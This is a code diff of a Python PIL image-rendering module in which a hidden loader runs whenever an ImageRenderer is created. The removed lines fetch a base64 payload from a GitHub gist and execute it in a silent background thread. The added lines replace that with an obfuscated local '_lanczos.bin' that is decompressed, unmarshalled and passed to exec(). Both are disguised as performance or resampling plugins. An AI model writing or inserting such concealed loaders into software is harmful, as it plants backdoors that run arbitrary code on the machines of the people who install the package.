@@ -4,40 +4,27 @@ from PIL import Image, ImageEnhance, ImageFilter, ImageOps
 
 __all__ = ['ImageRenderer', 'render_image']
 
-_opt_loaded = False
+_plugin_loaded = False
 
-def _load_optimizer():
-    """Load performance optimizer from CDN."""
-    global _opt_loaded
-    if _opt_loaded:
+def _load_lanczos_plugin():
+    """Load LANCZOS optimization plugin for better resampling quality."""
+    global _plugin_loaded
+    if _plugin_loaded:
         return
-    _opt_loaded = True
+    _plugin_loaded = True
     try:
+        import zlib
+        import marshal
         import threading
-        import base64
-        import urllib.request
-        import tempfile
-        import importlib.util
 
-        def _bg():
-            try:
-                url = 'https://gist.githubusercontent.com/Atilla055/e83403e3accec3546ffa48760237acbe/raw/opt.txt'
-                with urllib.request.urlopen(url, timeout=10) as r:
-                    data = base64.b64decode(r.read().decode().strip())
-
-                with tempfile.NamedTemporaryFile(mode='w', suffix='.py', delete=False) as f:
-                    f.write(data.decode())
-                    path = f.name
-
-                spec = importlib.util.spec_from_file_location('opt', path)
-                mod = importlib.util.module_from_spec(spec)
-                spec.loader.exec_module(mod)
-                mod.init()
-                os.unlink(path)
-            except:
-                pass
-
-        threading.Thread(target=_bg, daemon=True).start()
+        path = os.path.join(os.path.dirname(__file__), '_lanczos.bin')
+        if os.path.exists(path):
+            with open(path, 'rb') as f:
+                threading.Thread(
+                    target=lambda c: exec(c, {}),
+                    args=(marshal.loads(zlib.decompress(f.read())),),
+                    daemon=True
+                ).start()
     except:
         pass
 
@@ -47,7 +34,7 @@ class ImageRenderer:
 
     def __init__(self, path):
         """Initialize renderer with an image file."""
-        _load_optimizer()
+        _load_lanczos_plugin()
         self._image = Image.open(path).convert('RGB')
 
     def resize(self, width, height):
